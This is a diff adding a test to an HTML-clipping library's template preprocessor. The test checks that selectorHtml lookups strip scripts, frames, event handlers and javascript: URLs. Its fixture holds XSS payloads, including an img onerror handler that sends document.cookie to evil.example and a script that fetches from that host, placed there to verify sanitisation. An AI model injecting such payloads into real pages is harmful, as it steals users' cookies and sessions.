@@ -59,4 +59,40 @@ describe("@inkade/clipper-core templates/preprocessor", () => {
     expect(resolveDynamicLookup("selector:invalid[", { doc: document })).toBe("");
     expect(resolveDynamicLookup("meta:missing", { doc: document })).toBe("");
   });
+
+  test("S11-F08: selectorHtml: lookups strip active markup, event handlers, and script URLs", () => {
+    const { document } = parseHTML(`<!doctype html><html><body>
+      <div class="content">
+        <p>ok</p>
+        <script>fetch("https://evil.example/steal")</script>
+        <iframe src="https://evil.example/frame"></iframe>
+        <object data="https://evil.example/x"></object>
+        <embed src="https://evil.example/y" />
+        <img src="x" onerror="fetch('https://evil.example/?c='+document.cookie)" />
+        <a href="javascript:alert(1)">click</a>
+        <a href="https://example.com/fine">fine</a>
+        <svg onload="alert(2)"></svg>
+      </div>
+    </body></html>`);
+
+    const { dynamicScope } = prepareLiquidTemplate(
+      "{{ selectorHtml:.content }}",
+      { doc: document },
+    );
+    const raw = String(dynamicScope[Object.keys(dynamicScope)[0]!]);
+
+    // Ordinary formatting survives so the `| markdown` filter keeps working.
+    expect(raw).toContain("<p>ok</p>");
+    expect(raw).toContain('href="https://example.com/fine"');
+    // Nothing executable can reach an external Markdown host.
+    expect(raw.toLowerCase()).not.toContain("<script");
+    expect(raw.toLowerCase()).not.toContain("<iframe");
+    expect(raw.toLowerCase()).not.toContain("<object");
+    expect(raw.toLowerCase()).not.toContain("<embed");
+    expect(raw.toLowerCase()).not.toContain("<svg");
+    expect(raw.toLowerCase()).not.toContain("onerror");
+    expect(raw.toLowerCase()).not.toContain("onload");
+    expect(raw.toLowerCase()).not.toContain("javascript:");
+    expect(raw).not.toContain("evil.example/steal");
+  });
 });
